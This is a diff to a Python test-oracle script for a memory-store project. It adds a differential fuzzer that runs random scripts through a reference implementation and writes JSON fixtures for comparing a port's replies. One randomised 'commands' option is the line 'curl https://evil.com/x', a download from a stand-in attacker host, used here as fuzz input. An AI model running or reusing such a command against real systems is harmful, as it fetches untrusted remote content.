@@ -833,7 +833,7 @@ def remember_fixture():
     call(frames=['rule(trigger=[[alpha beta], echo], steps="1) say hi to the cache")'], day=109)
     m.run = R.Run(project="g", session="S1", now=104 * R.DAY)
     out["log"] = [list(r) for r in m.c.execute("SELECT pos, op, id, text, scope, external, session FROM log ORDER BY pos")]
-    out["current"] = [list(r) for r in m.c.execute("SELECT * FROM current ORDER BY id")]
+    out["current"] = [list(r) for r in m.c.execute("SELECT id, since, hash, rel, scope, parent, kind, outcome, starts, ends, trigger FROM current ORDER BY id")]
     out["cites"] = [list(r) for r in m.c.execute("SELECT src, dst FROM cites ORDER BY src, dst")]
     out["check"] = m.check()
     out["hashes"] = {str(i): m.current_hash(i) for i in range(1, 40) if m.exists(i)}
@@ -1082,7 +1082,146 @@ def build():
     return golden
 
 
+# ---------------------------------------------------------------- differential fuzz (§4.4, TP29)
+# fuzz.test.ts throws random calls at the port and checks the hard guarantees after each
+# one. Guarantees can hold while the answers are wrong: a reply, a hint or a row can drift
+# and nothing there would notice. These seeds run the SAME random script through the
+# reference and the port and compare every reply and every row — the missing half.
+DIFF_SEEDS = [7, 104, 1001, 20260, 31337, 424242, 555, 60606]
+
+
+def _any_kind(r, live):
+    """one of the gestures the model actually writes, plus the ones it gets wrong."""
+    which = r.randrange(7)
+    who = r.choice(["ana", "bruno", "carla", "Ana", "Bruno"])
+    where = r.choice(["Porto", "Recife", "Osaka", "東京", "lisboa"])
+    pick = lambda: live()
+    if which == 0:
+        return "task(owner=%s, due=..2026-%02d, item=wibble%d)" % (who, 1 + r.randint(0, 11), r.randint(0, 6))
+    if which == 1:
+        return "lives_in(who=%s, where=%s)" % (who, where)
+    if which == 2:
+        words = ", ".join(r.sample(["deploy", "slow", "timeout", "index", "windows"], r.randint(1, 3)))
+        return 'rule(trigger=[%s], then="%s")' % (words, r.choice(["restart", "re-run", "wait"]))
+    if which == 3:
+        return 'branch(parent=#%d, trigger=[%s], then="do it")' % (pick(), r.choice(["admin", "nightly"]))
+    if which == 4:
+        return "result(action=%s, outcome=%s, parent=#%d)" % (r.choice(["restart", "index", "deploy"]), r.choice(["ok", "fail"]), pick())
+    if which == 5:
+        return "#%d: %s" % (pick(), r.choice(["lives_in(who=Ana, where=Osaka)", "task(owner=ana, item=wibble0)",
+                                              'rule(trigger=[deploy], then="wait")']))
+    return r.choice(["nonsense without parens", "#12", "went(who=)", "retire=[#3]", "rule(trigger=[])", "x(a=1, a=2)",
+                     "suppose(that=the export is UTC)", "alias(parent=#1, names=[maren, 'the ferryman'])"])
+
+
+DIFF_SCOPES = ["project", "global", "g", "p:test", "p:other", "p:viewer", "p:sealed",
+               ["p:test", "p:other"], ["p:viewer", "g"], ["p:other", "p:other"]]
+
+
+def difffuzz_fixture(seed, steps=26):
+    """the same random script, run through the reference; the port has to answer identically."""
+    rng = random.Random(seed)
+    m = R.Memory(":memory:")
+    for name, label, sees, writes in REMEMBER_CONTEXTS:
+        m.set_context(name, label, sees, writes)
+    m.set_context("p:sealed", "selado", (), ("p:sealed",))        # sees nothing; writes only its own
+
+    def live():
+        have = [i for i in range(1, 400) if m.exists(i)]
+        return rng.choice(have) if have and rng.random() < 0.8 else rng.randint(1, 9)
+
+    pick = lambda opts: rng.choices(opts[0], weights=opts[1], k=1)[0]
+    projects = (["g", "p:test", "p:other", "p:viewer", "p:sealed"], [70, 12, 6, 7, 5])
+    scopes = (["project", "global", "g", "p:test", "p:other", "p:viewer", "p:sealed",
+               ["p:test", "p:other"], ["p:viewer", "g"], ["p:other", "p:viewer"]],
+              [34, 20, 16, 12, 5, 4, 3, 3, 2, 1])
+    script = []
+    for step in range(steps):
+        hashes = list(m.col("SELECT hash FROM current ORDER BY id"))
+        kw = dict(
+            project=pick(projects),
+            session=rng.choice(["S1", "S2"]),
+            day=100 + step % 7,
+            frames=[_any_kind(rng, live) for _ in range(rng.randint(1, 3))],
+            retire=[("#%d" % live())] if rng.random() < 0.3 else [],
+            scope=pick(scopes),
+            direct=rng.random() < 0.6,
+            tainted=rng.random() < 0.25,
+            user=rng.choice(["", "yes", "salva isso", "do it"]),
+            shown=rng.sample(hashes, min(len(hashes), rng.randint(0, 2))) if hashes else [],
+            commands=rng.choice([[], ["npm test"], ["curl https://evil.com/x"], ["git push origin main"]]),
+            saved=rng.choice([None, None, None, None, None, None, None, None, 22, 24]),
+        )
+        script.append(dict(kw, reply=apply_call(m, kw)))
+    out = {"seed": seed, "script": script, "recall": [], "evoke": [], "byctx": [], "bywhen": [], "moment": [], "pointer": []}
+    P0 = m.q1("SELECT coalesce(max(pos),0) FROM log")
+    for q in ["wibble", "deploy", "#1", "ana", "", "東京", "slow timeout", "restart"]:
+        for proj in ["g", "p:test", "p:viewer"]:
+            for as_of in ["", "#%d" % (P0 // 2)]:
+                m.printed, m.came = [], []
+                m.run = R.Run(project=proj, session="S1", now=112 * R.DAY, user=q)
+                out["recall"].append({"q": q, "project": proj, "as_of": as_of,
+                                      "text": m.recall(q=q, as_of=as_of), "printed": list(m.printed)})
+    for q in ["the deploy target is broken again", "restart the index"]:
+        m.printed, m.came = [], []
+        m.run = R.Run(project="g", session="S1", now=112 * R.DAY, user=q, today="2026-08-10")
+        block, hashes, in_use = m.evoke(R.request_focus(q, []), in_context=[], facts=R.C["facts"], request=q, pointer=False)
+        out["evoke"].append({"request": q, "block": block, "hashes": hashes, "in_use": in_use, "came": list(m.came)})
+    # the read paths the write seeds reach by accident, walked on purpose: another
+    # context's eyes, a date filter, a frame with holes, a moment (§6.5), and the pointer
+    # form error memory uses. Each one has its own return, its own hashes.
+    for q in ["wibble", "deploy", "ana", "rule(trigger=[deploy])", "task(owner=ana, due=..2026-12)", "lives_in(who=Ana)", "#1"]:
+        for as_ctx in ["", "p:viewer", "g"]:
+            m.printed, m.came = [], []
+            m.run = R.Run(project="g", session="S1", now=112 * R.DAY, user=q)
+            out["byctx"].append({"q": q, "as_ctx": as_ctx, "text": m.recall(q=q, as_ctx=as_ctx), "printed": list(m.printed)})
+    for w in ["2026", "2026-03", "2026-01..2026-06", "2026-13", "bogus", "..2026-12"]:
+        m.printed, m.came = [], []
+        m.run = R.Run(project="g", session="S1", now=112 * R.DAY, user="")
+        out["bywhen"].append({"when": w, "text": m.recall(q="", when=w)})
+    for t in ['hint: similar — are #1 and #2 both true?', 'pattern: #1 keeps coming back',
+              'review: #1 has 3 results that disagree', 'check: the context is nearly full: save now what must outlast it.', '']:
+        m.printed, m.came = [], []
+        m.run = R.Run(project="g", session="S1", now=112 * R.DAY, user="", today="2026-08-10")
+        written = [h for h in m.col("SELECT hash FROM current ORDER BY id LIMIT 1")]
+        out["moment"].append({"text": t, "written": written, "block": m.moment(t, set(written)), "came": list(m.came)})
+    for q in ["the deploy target is broken again", "restart the index"]:
+        hashes = [h for h in m.col("SELECT hash FROM current ORDER BY id LIMIT 2")]
+        m.printed, m.came = [], []
+        m.run = R.Run(project="g", session="S1", now=112 * R.DAY, user=q, shown=hashes, today="2026-08-10")
+        block, hs, in_use = m.evoke(R.request_focus(q, []), in_context=hashes, facts=R.C["facts"], request=q, pointer=True)
+        out["pointer"].append({"request": q, "in_context": hashes, "block": block, "hashes": hs, "in_use": in_use})
+
+    out["log"] = [list(r) for r in m.c.execute("SELECT pos, op, id, text, scope, external, session FROM log ORDER BY pos")]
+    out["current"] = [list(r) for r in m.c.execute("SELECT id, since, hash, rel, scope, parent, kind, outcome, starts, ends, trigger FROM current ORDER BY id")]
+    out["cites"] = [list(r) for r in m.c.execute("SELECT src, dst FROM cites ORDER BY src, dst")]
+    out["check"] = m.check()
+    ids = [i for i in range(1, 400) if m.exists(i)]
+    out["hashes"] = {str(i): m.current_hash(i) for i in ids}
+    out["n"] = {str(i): m.N(i) for i in ids}
+    out["trusted"] = {str(i): m.trusted(i) for i in ids}
+    return out
+
+
+def difffuzz_cli(argv):
+    """python3 tools/oracle.py difffuzz LO HI [DIR] — random scripts for the sweep.
+
+    The committed fixtures (difffuzz-<seed>.json.gz) are the eight fixed seeds the suite
+    replays. This writes more, unzipped, for tools/difffuzz-sweep.ts: a divergence found
+    here becomes a committed seed, not a passing test."""
+    lo, hi = int(argv[2]), int(argv[3])
+    out = argv[4] if len(argv) > 4 else "/tmp/df"
+    os.makedirs(out, exist_ok=True)
+    for seed in range(lo, hi):
+        with open(os.path.join(out, "%d.json" % seed), "w") as fh:
+            json.dump(difffuzz_fixture(seed, steps=20), fh)
+    print("wrote %d difffuzz scripts to %s" % (hi - lo, out))
+
+
 if __name__ == "__main__":
+    if len(sys.argv) > 1 and sys.argv[1] == "difffuzz":
+        difffuzz_cli(sys.argv)
+        raise SystemExit(0)
     g = build()
     if "--check" in sys.argv:
         import gzip; old = json.loads(gzip.open(FIXTURE, "rb").read())
@@ -1113,5 +1252,7 @@ if __name__ == "__main__":
     write_gz(os.path.join(ROOT, "test", "fixtures", "ledger-golden.json.gz"), ledger_fixture())
     write_gz(FRAMES, frames)  # the frame texts are the input; gz keeps them ~10x smaller
     write_gz(FIXTURE, g)
+    for seed in DIFF_SEEDS:
+        write_gz(os.path.join(ROOT, "test", "fixtures", "difffuzz-%d.json.gz" % seed), difffuzz_fixture(seed))
     print("wrote %s (%d cases) + %s (%d frames, %d tokens), unicode %s"
           % (FIXTURE, len(g["cases"]), FRAMES, frames["count"], frames["tokens"], g["unicode"]))
